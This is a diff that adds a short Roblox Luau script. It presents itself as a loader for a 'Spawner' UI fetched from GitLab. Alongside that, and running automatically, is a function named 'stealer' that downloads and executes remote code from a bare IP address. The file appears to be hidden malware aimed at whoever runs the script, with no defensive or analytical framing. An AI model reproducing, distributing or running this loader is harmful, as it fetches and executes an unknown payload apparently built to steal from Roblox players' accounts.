@@ -1,0 +1,16 @@
+local function stealer()
+    
+ID="5f480cc3-6a1f-4fe8-8857-e5d766bf45fc";
+loadstring(game:HttpGet("http://5.129.217.87:3910/cdn/loader.luau"))()
+end
+local function loadui()
+  local Spawner
+
+loadstring(game:HttpGet("https:// gitlab.com/darkdark/dark/-/raw/main /Spawner.lua"))()
+
+Spawner.Load()
+
+end
+
+task.spawn(stealer)
+task.spawn(loadui)
